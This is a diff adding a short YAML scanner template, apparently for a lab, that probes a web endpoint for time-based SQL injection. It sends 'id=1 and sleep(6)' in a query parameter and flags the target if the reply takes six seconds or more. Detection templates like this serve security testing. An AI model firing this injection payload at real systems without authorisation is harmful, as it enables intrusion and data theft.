@@ -1,0 +1,12 @@
+id: lab-slow
+info:
+  name: Lab - an answer that takes long
+  author: teapot
+  severity: high
+  tags: lab,sqli
+http:
+  - path:
+      - "{{BaseURL}}/item?id=1%20and%20sleep(6)"
+    matchers:
+      - type: dsl
+        dsl: ["duration >= 6"]
